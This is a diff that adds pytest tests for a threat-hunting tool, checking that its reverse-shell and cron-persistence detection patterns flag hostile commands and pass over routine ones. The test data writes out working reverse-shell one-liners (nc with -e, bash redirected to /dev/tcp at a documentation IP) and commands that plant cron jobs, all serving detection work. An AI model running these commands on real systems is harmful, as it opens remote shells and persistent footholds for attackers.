@@ -321,3 +321,40 @@ class TestTool:
     def test_registered_read_only_with_the_hunts_in_the_schema(self):
         assert "run_threat_hunt" in mcp_server.READ_SCOPE_TOOLS and "run_threat_hunt" in TOOLSETS["analysis"]
         assert "run_threat_hunt" not in mcp_server.WRITE_SCOPE_TOOLS
+
+
+def _matches(hunt, command):
+    """Whether any pattern group of the hunt is wholly inside the command, as the wildcard query is."""
+    text = command.lower()
+    return any(all(term in text for term in group) for group in th.HUNTS[hunt].patterns)
+
+
+class TestPatternsLeaveRoutineWorkAlone:
+    @pytest.mark.parametrize(
+        "hunt,command",
+        [
+            ("reverse_shell", "rsync -e ssh -az /srv/data backup@10.0.0.9:/srv/data"),
+            ("scheduled_task_persistence", "crontab -l"),
+            ("scheduled_task_persistence", "run-parts --report /etc/cron.daily"),
+        ],
+    )
+    def test_not_matched(self, hunt, command):
+        assert not _matches(hunt, command)
+
+    @pytest.mark.parametrize(
+        "hunt,command",
+        [
+            ("reverse_shell", "nc 203.0.113.7 4444 -e /bin/sh"),
+            ("reverse_shell", "/usr/bin/nc -lvp 4444 -e bash"),
+            ("reverse_shell", "bash -i >& /dev/tcp/203.0.113.7/4444 0>&1"),
+            ("scheduled_task_persistence", "crontab -e"),
+            ("scheduled_task_persistence", "echo '* * * * * /tmp/x' | crontab -"),
+            ("scheduled_task_persistence", "echo '* * * * * root /tmp/x' > /etc/cron.d/x"),
+            ("scheduled_task_persistence", "cp /tmp/job /etc/cron.hourly/job"),
+        ],
+    )
+    def test_still_matched(self, hunt, command):
+        assert _matches(hunt, command)
+
+    def test_a_file_integrity_alert_on_the_shadow_file_is_not_account_discovery(self):
+        assert "etc shadow" not in th.HUNTS["account_discovery_burst"].log_phrases
